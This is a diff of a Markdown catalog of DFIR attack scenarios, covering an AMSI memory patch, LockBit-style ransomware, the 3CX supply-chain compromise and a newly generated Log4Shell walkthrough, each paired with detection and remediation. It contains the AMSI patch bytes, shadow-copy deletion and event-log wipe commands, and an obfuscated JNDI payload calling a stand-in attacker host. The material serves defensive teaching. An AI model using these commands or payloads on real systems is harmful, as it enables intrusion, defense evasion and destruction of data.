@@ -35,22 +35,22 @@
 
 ## 2. Fileless AMSI Memory Bypass & Reflective DLL Injection
 - **Scenario ID:** `amsi-reflective-dll`
-- **Code:** T1562.001 / T1620
+- **Code:** T1685 / T1620
 - **Canonical URL:** https://www.attackexplorer.com/scenarios/amsi-reflective-dll
 - **Category:** Malware & Process Execution (`MALWARE`)
 - **Severity:** CRITICAL
-- **MITRE ATT&CK Techniques:** T1059.001 (Command and Scripting Interpreter: PowerShell), T1562.001 (Impair Defenses: Disable or Modify Tools), T1562.001 (Impair Defenses: AMSI Memory Patching), T1620 (Reflective Code Loading)
+- **MITRE ATT&CK Techniques:** T1059.001 (Command and Scripting Interpreter: PowerShell), T1685 (Disable or Modify Tools), T1685 (Disable or Modify Tools: AMSI Memory Patching), T1620 (Reflective Code Loading)
 - **CVEs / Advisories:** CVE-2023-23397, CVE-2024-21351
 - **Executive Summary:** Hidden PowerShell (`PID 5412`) spawned by `winword.exe` (`PID 3820`) on `WKS-FIN-09` resolves `amsi.dll!AmsiScanBuffer` (`0x7FF9C2142840`) inside its own Ring 3 address space, unlocks the signed code page with `VirtualProtect` (`0x20 -> 0x40`), overwrites its opening six bytes with `B8 57 00 07 80 C3` (`mov eax, 0x80070057; ret` = `E_INVALIDARG`) before restoring `0x20 RX`, and then streams a 184 KB reflective payload from `198.51.100.74:443` straight into unbacked `MEM_PRIVATE RWX` RAM (`0x000001E4A2100000`) with zero bytes written to NTFS. Defenders catch the chain through PowerShell Operational Event ID 4104, Kernel `EtwTiLogProtectVM`, Sysmon Event ID 3, and `.NET` Runtime ETW Event ID 152.
 - **Kill-Chain Stages (4):**
   1. **[T1059.001] ENCODED POWERSHELL STAGER & AMSI ADDRESS LOOKUP**: `winword.exe` spawns hidden encoded `powershell.exe` resolving `amsi.dll!AmsiScanBuffer` (`0x7FF9C2142840`) while PowerShell Operational EID 4104 captures the plaintext script block pre-bypass.
-  2. **[T1562.001] VIRTUALPROTECT MEMORY GUARD UNLOCK (RX -> RWX)**: `VirtualProtect(0x7FF9C2142840, 6, 0x40, &old)` triggers Copy-on-Write inside PID 5412 and emits Ring 0 `EtwTiLogProtectVM`.
-  3. **[T1562.001] 6-BYTE PROLOGUE SHORT-CIRCUIT PATCH & RE-LOCK**: `Marshal.Copy` replaces `4C 8B DC 49 89 5B` with `B8 57 00 07 80 C3` (`E_INVALIDARG`), silencing Defender (`MpOav.dll`), then restores `PAGE_EXECUTE_READ (0x20)`.
+  2. **[T1685] VIRTUALPROTECT MEMORY GUARD UNLOCK (RX -> RWX)**: `VirtualProtect(0x7FF9C2142840, 6, 0x40, &old)` triggers Copy-on-Write inside PID 5412 and emits Ring 0 `EtwTiLogProtectVM`.
+  3. **[T1685] 6-BYTE PROLOGUE SHORT-CIRCUIT PATCH & RE-LOCK**: `Marshal.Copy` replaces `4C 8B DC 49 89 5B` with `B8 57 00 07 80 C3` (`E_INVALIDARG`), silencing Defender (`MpOav.dll`), then restores `PAGE_EXECUTE_READ (0x20)`.
   4. **[T1620] ZERO-DISK DOWNLOAD & IN-MEMORY REFLECTIVE LOAD**: `WebClient.DownloadData` + `[System.Reflection.Assembly]::Load($bytes)` maps an unbacked `MEM_PRIVATE RWX` PE at `0x000001E4A2100000` (0 NTFS bytes, zero Sysmon EID 11), correlated via Sysmon EID 3 and `.NET` ETW EID 152.
 - **Primary Authoritative Sources (3):**
   - Microsoft Learn — *Antimalware Scan Interface (AMSI) Developer Architecture* (`MS-AMSI-ARCH`): https://learn.microsoft.com/en-us/windows/win32/amsi/antimalware-scan-interface-portal
   - Microsoft PowerShell Team — *PowerShell Operational Log Event ID 4104 (Script Block Logging)* (`MS-PS-EID-4104`): https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.core/about/about_logging_windows
-  - The MITRE Corporation & Defender Threat Intelligence — *MITRE ATT&CK T1620 & T1562.001: Reflective Code Loading & AMSI Memory Patching* (`ATT&CK-T1620-T1562`): https://attack.mitre.org/techniques/T1620/
+  - The MITRE Corporation & Defender Threat Intelligence — *MITRE ATT&CK T1620 & T1685: Reflective Code Loading & AMSI Memory Patching* (`ATT&CK-T1620-T1685`): https://attack.mitre.org/techniques/T1620/
 
 ---
 
@@ -60,14 +60,14 @@
 - **Canonical URL:** https://www.attackexplorer.com/scenarios/ransomware-shadow-wipe
 - **Category:** Ransomware & Extortion (`RANSOMWARE_EXTORTION`)
 - **Severity:** CRITICAL
-- **MITRE ATT&CK Techniques:** T1569.002 (System Services: Service Execution), T1490 (Inhibit System Recovery), T1486 (Data Encrypted for Impact), T1070.001 (Indicator Removal: Clear Windows Event Logs)
+- **MITRE ATT&CK Techniques:** T1569.002 (System Services: Service Execution), T1490 (Inhibit System Recovery), T1486 (Data Encrypted for Impact), T1685.005 (Disable or Modify Tools: Clear Windows Event Logs)
 - **CVEs / Advisories:** CISA AA23-165A (Understanding Ransomware Threat Actors: LockBit), CVE-2023-4966
 - **Executive Summary:** Compromised Domain Admin credentials on `JUMP-OPS-02` (`10.10.15.8`) push `lb3_black.exe` over SMB `ADMIN$` (`WinSec EID 5145`) and register `PSEXESVC` (`System EID 7045`) as `NT AUTHORITY\SYSTEM` on `FS-CORP-01` (`10.10.50.14`) to launch `lb3_black.exe -pass 8f91c2a0` (`PID 6412`). The locker wipes Volume Shadow Copies (`vssadmin`, `wmic`, `bcdedit`) and halts `VSS`/`sqlservr`/`VeeamBackupSvc` (`EID 7036`), encrypts the opening `4 KB–64 KB` header of `4,820` files across `D:\Finance_Shares\`, `D:\HR_Records\`, and `D:\CAD_Archives\` in `11.4s` via 8-thread asynchronous IOCP `ChaCha20 + RSA-2048` (`*.lockbit`), drops `Restore-My-Files.txt` + `lb3_wall.bmp`, and executes `wevtutil.exe cl Security` (`PID 6618`, `WinSec EID 1102`) while off-host SIEM preserves the complete attack timeline.
 - **Kill-Chain Stages (4):**
   1. **[T1569.002] LATERAL PSEXEC STAGING & SYSTEM SERVICE CREATION**: `JUMP-OPS-02` copies `lb3_black.exe` to `ADMIN$` (`EID 5145`) and starts `PSEXESVC` (`EID 7045`) to launch password-gated `lb3_black.exe -pass 8f91c2a0` (`PID 6412`).
   2. **[T1490] SHADOW COPY PURGE & BACKUP SERVICE TERMINATION**: `vssadmin.exe delete shadows /all /quiet` (`PID 6504`), `wmic shadowcopy delete`, `bcdedit.exe` recovery lockout (`PID 6540`), and stopping `VSS`/`sqlservr`/`VeeamBackupSvc` (`EID 7036`).
   3. **[T1486] HIGH-SPEED IOCP INTERMITTENT ENCRYPTION**: 8-thread `CreateIoCompletionPort` workers seal the opening `4 KB–64 KB` header of `4,820` files in `11.4s` with `ChaCha20` + `RSA-2048` and append `.lockbit` while excluding `C:\Windows`.
-  4. **[T1070.001] RANSOM NOTE DROP & SECURITY EVENT LOG WIPE**: `Restore-My-Files.txt` drops across shares (`Sysmon EID 11`), `lb3_wall.bmp` replaces the desktop wallpaper (`Sysmon EID 13`), and `wevtutil.exe cl Security` (`PID 6618`) stamps `WinSec EID 1102` while off-host SIEM retains every earlier alert.
+  4. **[T1685.005] RANSOM NOTE DROP & SECURITY EVENT LOG WIPE**: `Restore-My-Files.txt` drops across shares (`Sysmon EID 11`), `lb3_wall.bmp` replaces the desktop wallpaper (`Sysmon EID 13`), and `wevtutil.exe cl Security` (`PID 6618`) stamps `WinSec EID 1102` while off-host SIEM retains every earlier alert.
 - **Primary Authoritative Sources (3):**
   - CISA / FBI / MS-ISAC Joint Advisory — *Understanding Ransomware Threat Actors: LockBit (AA23-165A)*: https://www.cisa.gov/news-events/cybersecurity-advisories/aa23-165a
   - MITRE ATT&CK — *T1490 Inhibit System Recovery & T1486 Data Encrypted for Impact*: https://attack.mitre.org/techniques/T1490/
@@ -81,12 +81,12 @@
 - **Canonical URL:** https://www.attackexplorer.com/scenarios/3cx-desktopapp-supply-chain-lazarus
 - **Category:** Supply Chain & CI/CD (`SUPPLY_CHAIN_CICD`)
 - **Severity:** CRITICAL
-- **MITRE ATT&CK Techniques:** T1195.002 (Supply Chain Compromise: Compromise Software Supply Chain), T1574.002 (Hijack Execution Flow: DLL Side-Loading), T1102.001 (Web Service: Dead Drop Resolver), T1555.003 (Credentials from Web Browsers)
+- **MITRE ATT&CK Techniques:** T1195.002 (Supply Chain Compromise: Compromise Software Supply Chain), T1574.001 (Hijack Execution Flow: DLL), T1102.001 (Web Service: Dead Drop Resolver), T1555.003 (Credentials from Web Browsers)
 - **CVEs / Advisories:** CVE-2023-29059 (CVSS 9.8 CRITICAL)
 - **Executive Summary:** Pivoting from a prior trojanized Trading Technologies `X_TRADER` binary, Lazarus (`UNC4736` / `Labyrinth Chollima`) tampered with the 3CX CI/CD build server to swap `ffmpeg.dll` (unsigned sideload proxy) and `d3dcompiler_47.dll` (`0xFEEDFACE` + 312 KB RC4 payload) prior to genuine 3CX Ltd EV Authenticode signing (`v18.12.407`). On trading workstation `WKS-TRD-14` (`10.10.8.41`), signed `3CXDesktopApp.exe` (`PID 7120`) sideloads `ffmpeg.dll`, decrypts the payload with RC4 key `3jB(2bsG#@c7` into unbacked `MEM_PRIVATE RWX` RAM (`0x000001C948200000`), sleeps ~7 days before fetching GitHub `IconStorages/images/main/icon12.ico` trailing Base64 past EOF to contact `akamaitechcloudservices[.]com`, and executes `ICONICSTEALER` (`0x000001C948280000`) plus selective `Gopuram` backdoor deployment—exposed by `Sysmon EID 7/22/3` and behavioral EDR alerts on a VoIP binary reading Chrome/Edge `Login Data`.
 - **Kill-Chain Stages (4):**
   1. **[T1195.002] CASCADING X_TRADER PIVOT & PRE-SIGNING CI/CD SWAP**: `ffmpeg.dll` and `d3dcompiler_47.dll` swapped before valid 3CX EV Authenticode signing (`3CXDesktopApp-18.12.407.msi`); `Sysmon EID 7` catches unsigned child DLL loading.
-  2. **[T1574.002] DLL SIDELOAD, 0xFEEDFACE MARKER & RC4 UNBACKED RWX**: `ffmpeg.dll` parses `0xFEEDFACE` in `d3dcompiler_47.dll` (`0x7FF8A1000000`) and RC4-decrypts (`3jB(2bsG#@c7`) 312 KB shellcode into `MEM_PRIVATE RWX` (`0x000001C948200000`).
+  2. **[T1574.001] DLL SIDELOAD, 0xFEEDFACE MARKER & RC4 UNBACKED RWX**: `ffmpeg.dll` parses `0xFEEDFACE` in `d3dcompiler_47.dll` (`0x7FF8A1000000`) and RC4-decrypts (`3jB(2bsG#@c7`) 312 KB shellcode into `MEM_PRIVATE RWX` (`0x000001C948200000`).
   3. **[T1102.001] GITHUB ICONSTORAGES .ICO DEAD-DROP RESOLVER**: After dormancy, `PID 7120` fetches `raw.githubusercontent.com/IconStorages/images/main/icon12.ico` (`Sysmon EID 22/3`) and extracts trailing Base64 past EOF pointing to `akamaitechcloudservices[.]com`.
   4. **[T1555.003] ICONICSTEALER, SELECTIVE GOPURAM & BEHAVIORAL EDR**: `ICONICSTEALER` (`0x000001C948280000`) reads Chrome/Edge `Login Data` and hands high-value finance/crypto victims to `Gopuram`, triggering CrowdStrike Falcon behavioral alerts.
 - **Primary Authoritative Sources (3):**
@@ -200,28 +200,7 @@
 
 ---
 
-## 10. Apache Log4Shell — JNDI Lookup Injection, Rogue LDAP Class Loading & RCE
-- **Scenario ID:** `log4shell-dfir`
-- **Code:** CVE-2021-44228
-- **Canonical URL:** https://www.attackexplorer.com/scenarios/log4shell-dfir
-- **Category:** Network & C2 Exfiltration (`NETWORK_WEB`)
-- **Severity:** CRITICAL
-- **MITRE ATT&CK Techniques:** T1190 (Exploit Public-Facing Application), T1203 (Exploitation for Client Execution), T1105 (Ingress Tool Transfer)
-- **CVEs / Advisories:** CVE-2021-44228 (CVSS 10.0 CRITICAL), CVE-2021-45046
-- **Executive Summary:** An external HTTP request carrying a JNDI lookup expression inside the `User-Agent` header reaches `APP-WEB-01` running Apache `log4j-core 2.14.1`. When Log4j formats the untrusted header, `JndiLookup` evaluates the expression and forces the Java server to connect outbound over LDAP TCP/1389 to rogue directory `198.51.100.77`, retrieve a remote Java class reference (`javaCodeBase` / `javaFactory`), and spawn `/bin/sh` child processes under `java.exe` (`Sysmon EID 1/3`, Suricata JNDI signature). Defenders patch to Log4j `2.17.1+`, enforce outbound LDAP/RMI egress blocks, and hunt `java` spawning shell interpreters.
-- **Kill-Chain Stages (4):**
-  1. **[T1190] UNTRUSTED HTTP HEADER CONTAINING JNDI LOOKUP EXPRESSION**: Web request injects JNDI string into `User-Agent`, reaching Log4j `2.14.1` logger on `APP-WEB-01`.
-  2. **[T1190] OUTBOUND JVM LDAP TCP/1389 LOOKUP TO ROGUE DIRECTORY**: `JndiManager` resolves the expression by connecting outbound to `198.51.100.77:1389` (`Sysmon EID 3`, Suricata alert).
-  3. **[T1105] REMOTE CLASS REFERENCE FETCH & IN-JVM CLASS INITIALIZATION**: Rogue LDAP returns a `javaCodeBase` reference prompting class retrieval and execution inside the JVM (`java.exe`).
-  4. **[T1203] JAVA CHILD SHELL EXECUTION, SIEM CORRELATION & LOG4J 2.17.1+ PATCH**: `java` spawns `/bin/sh` (`Sysmon EID 1` / `auditd`), contained via Log4j `2.17.1+` upgrade and egress LDAP/RMI blocks.
-- **Primary Authoritative Sources (3):**
-  - Apache Logging Services — *Apache Log4j Security Vulnerabilities (CVE-2021-44228 / CVE-2021-45046)*: https://logging.apache.org/log4j/2.x/security.html
-  - CISA Advisory — *Apache Log4j Vulnerability Guidance (CVE-2021-44228)*: https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance
-  - MITRE ATT&CK — *T1190 Exploit Public-Facing Application & T1105 Ingress Tool Transfer*: https://attack.mitre.org/techniques/T1190/
-
----
-
-## 11. DNS Tunneling Data Exfiltration & Covert TXT/A C2 Channel
+## 10. DNS Tunneling Data Exfiltration & Covert TXT/A C2 Channel
 - **Scenario ID:** `dns-tunneling-exfil`
 - **Code:** T1071.004
 - **Canonical URL:** https://www.attackexplorer.com/scenarios/dns-tunneling-exfil
@@ -239,3 +218,33 @@
   - MITRE ATT&CK — *T1071.004 Application Layer Protocol: DNS & T1048.003 Exfiltration Over Alternative Protocol*: https://attack.mitre.org/techniques/T1071/004/
   - SANS Institute — *Detecting DNS Tunneling Through Entropy and Query Analytics*: https://www.sans.org/white-papers/34152/
   - Microsoft Sysinternals — *Sysmon Event ID 22: DNSEvent (DNS Query)*: https://learn.microsoft.com/en-us/sysinternals/downloads/sysmon#event-id-22-dnsevent-dns-query
+
+<!-- generated: scenarios without a hand-written entry -->
+## Log4Shell (CVE-2021-44228): A Logged Header Makes a Java Server Run Foreign Code
+- **Scenario ID:** `log4shell-dfir`
+- **Code:** CVE-2021-44228
+- **Canonical URL:** https://www.attackexplorer.com/scenarios/log4shell-dfir
+- **Category:** `NETWORK_WEB`
+- **Severity:** CRITICAL
+- **MITRE ATT&CK Techniques:** T1190 (Exploit Public-Facing Application), T1059.004 (Command and Scripting Interpreter: Unix Shell)
+- **CVEs / Advisories:** CVE-2021-44228 (CVSS 10.0 CRITICAL), CVE-2021-45046 (CVSS 9.0 CRITICAL)
+- **Executive Summary:** A small company has a clerk with one duty: copy every note into the logbook. A stranger hands in a note with a red telephone sign. The clerk should copy the sign like any other text, but an old rule book says that this sign means “dial”. The clerk stops writing, lifts the red telephone and calls the stranger’s partner. After the call the clerk opens the back door from the inside, and an unknown device ends up in the server rack. The repair is a pulled outside line and a new rule book that knows only one order: copy. In this scenario (CVE-2021-44228, called Log4Shell) an attacker sends a web request with a special text in a header, then the logging library Log4j evaluates this text and asks the attacker’s server for an object, and Java downloads a program and starts a shell. Steps #1 to #3 follow this way through the gateway, the library and the operating system, with the log line that each step leaves behind (Nginx, Zeek and auditd). Step #4 shows the repair, a firewall that denies outbound traffic by default and a rebuilt server with Log4j 2.17.1. The memory section compares the old and the new process (PID 4418 and PID 6230) and shows which table entry makes the difference.
+- **Kill-Chain Stages (4):**
+  1. **[T1190] A Nested Header Passes the Text Filter**: A guard at the entrance has one picture of a forbidden sign. The first parcel shows exactly this sign, and the guard takes it off the belt. The second parcel shows the same sign cut into three pieces. It does not look like the picture, so the guard lets it through to the clerk in the office. Every web request contains headers (short named fields such as the browser type or the wanted version of a service). Many programs write some of them to a log file. The attacker puts a text into such a field that Log4j understands as an order. The gateway in front of the server looks for this text and refuses it. The second request writes one letter in a roundabout way (as a small order that means “the letter j in lower case”). A filter that compares fixed texts does not recognise this form. EDGE-GW-02 checks the header X-Api-Version for the text ${jndi: (the beginning of a lookup expression in Log4j). Request 1 contains it and is answered with 403. Request 2 contains ${${lower:j}ndi:ldap://198.51.100.42:1389/a} (an expression inside an expression). The gateway does not evaluate anything, so it finds no match and forwards the request to APP-JVM-01. The billing service there answers with 200, and the gateway passes this answer on. The public Suricata rule 2034647 has the same limit, because it also searches for the literal text. The project OWASP Core Rule Set had published rule 1005 in December 2021, which recognises nested expressions, but it was not enabled here. Newer versions of the rule set contain rule 944150 for the same purpose. On the diagram, follow Step #1 / Link #1 (#1→ PLAIN TEXT REFUSED / ⇠#1 RESP HTTP 403) from Node ① (#1 Attacker (198.51.100.42)) to Node ② (#2 EDGE-GW-02).
+  2. **[T1190] Log4j Evaluates the Header and Calls the Attacker**: The clerk copies an ordinary note into the logbook and puts it into the tray. The next note carries the red telephone sign. In the middle of the line the clerk stops, lays the pen down, lifts the red telephone and dials. Outside, a stranger answers. The line in the logbook stays unfinished. A log library has a simple task: take a text and write it to a file. Log4j could do more. It replaced expressions in curly brackets by a value (for example by the current date). One of these expressions, jndi, asks a directory server for an object (a directory is a kind of address book in the network). The mistake was that Log4j searched for such expressions in the logged text itself. This text came from the attacker, so the attacker decided which server was asked. The class MessagePatternConverter (it writes the text of the message) finds "${" and passes the text on. StrSubstitutor first resolves the inner part and gets the letter j. The class Interpolator now sees the prefix jndi and looks it up in its table strLookupMap (a list that connects each prefix with a helper object). The helper is JndiLookup, and it opens an LDAP connection to 198.51.100.42 on port 1389. All versions from 2.0-beta9 to 2.14.1 behave like this without any special setting, except the repair releases for older Java versions (2.3.1 and later 2.3.x, 2.12.2 and later 2.12.x). The switch formatMsgNoLookups exists only since 2.10, and Apache calls it an insufficient protection. On the diagram, follow Step #2 / Link #2 (#2→ LDAP TO THE INTERNET / ⇠#2 RESP TCP 1389) from Node ④ (#4 java, PID 4418) to Node ① (#1 Attacker (198.51.100.42)).
+  3. **[T1059.004] Java Downloads a Class and Starts a Shell**: The call told the clerk what to do next. A stranger lifts a red box out of a van behind the house. The clerk slides the back door open from the inside, takes an unknown device out of the box and puts it into the server rack. One lamp after another turns red, and the camera in the corner has recorded everything. The directory answer does not contain the object itself. It contains the name of a program part (in Java called a class) and the web address where it lies. Old Java versions follow this address, download the file and run it. The downloaded code now works inside the billing service and has the same rights. It starts a shell (a program that accepts commands), and the attacker has reached the goal: commands on a foreign server. The answer names the class Job and http://198.51.100.42:8888/ in the attribute javaCodeBase (the place from which Java may load the class). Java 8u181 sends GET /Job.class, loads the file into PID 4418 and runs it. The class calls /bin/sh -c id (a harmless test that prints the current account). From Java 8u191 on this direct way is closed by default. That is no complete protection, because attackers can use classes that are already installed on the server. An update of Log4j is therefore necessary on every Java version. On the diagram, follow Step #3 / Link #3 (#3→ JAVA STARTS A SHELL / ⇠#3 ACK PID 5102) from Node ④ (#4 java, PID 4418) to Node ⑥ (#6 Zeek and auditd).
+  4. **[T1190] Outbound Traffic Is Denied and the Server Rebuilt**: An engineer pulls the plug of the outside line and closes the cabinet. Then the red rule book goes into a crate, and a green one takes its place. The same red note lies on the desk again. This time the clerk copies it line by line, nobody touches the telephone, and the stranger outside walks away. Two measures work together. The firewall stops new connections from the server to unknown addresses (it allows only what is on a list). That takes effect at once, even while the old library is still running. Connections that are already open must be cut as well, because the foreign code may have opened one before. The second measure removes the cause: a new version of Log4j that no longer evaluates the logged text. Because foreign code already ran on this server, an update alone is not enough here. The server is built anew, and all passwords and keys that it knew are changed. FW-EGRESS-01 gets a rule that denies outbound connections by default (blocking only the well-known LDAP ports would not help, because the attacker chooses the port). Next, the memory of PID 4418 is saved, because the rebuild destroys it. Then APP-JVM-01 is rebuilt with log4j-core 2.17.1. The change came in several releases: 2.15.0 turned message lookups off, 2.16.0 removed them and disabled JNDI by default, 2.17.0 removed LDAP from JNDI, and 2.17.1 fixed one more flaw in the JDBC appender (CVE-2021-44832, a different attack way). CISA names 2.17.1 for Java 8, 2.12.4 for Java 7 and 2.3.2 for Java 6. For a new project, take a current release. On the diagram, follow Step #4 / Link #4 (#4→ OUTBOUND DENIED / ⇠#4 RESP DROP) from Node ④ (#4 java, PID 4418) to Node ⑤ (#5 FW-EGRESS-01).
+- **Primary Authoritative Sources (9):**
+  - Apache Software Foundation — *Apache Logging Services: Security*: https://logging.apache.org/security.html
+  - Apache Software Foundation — *Log4j 2.14.1 source code: Interpolator.java*: https://github.com/apache/logging-log4j2/blob/rel/2.14.1/log4j-core/src/main/java/org/apache/logging/log4j/core/lookup/Interpolator.java
+  - NIST National Vulnerability Database — *CVE-2021-44228 Detail*: https://nvd.nist.gov/vuln/detail/CVE-2021-44228
+  - CISA and partner agencies — *Mitigating Log4Shell and Other Log4j-Related Vulnerabilities*: https://www.cisa.gov/news-events/cybersecurity-advisories/aa21-356a
+  - CISA — *Apache Log4j Vulnerability Guidance*: https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance
+  - Zeek Project — *Zeek 7.0 test baseline: conn.log of an LDAP connection on another port*: https://github.com/zeek/zeek/blob/v7.0.0/testing/btest/Baseline/scripts.base.protocols.ldap.diff_port/conn.log
+  - Moritz Bechler — *PSA: Log4Shell and the current state of JNDI injection*: https://mbechler.github.io/2021/12/10/PSA_Log4Shell_JNDI_Injection
+  - OWASP Core Rule Set — *CRS and Log4j / Log4Shell / CVE-2021-44228*: https://coreruleset.org/20211213/crs-and-log4j-log4shell-cve-2021-44228/
+  - SigmaHQ — *Suspicious Java Children Processes*: https://github.com/SigmaHQ/sigma/blob/master/rules/linux/process_creation/proc_creation_lnx_susp_java_children.yml
+
+---
+
+<!-- end generated -->
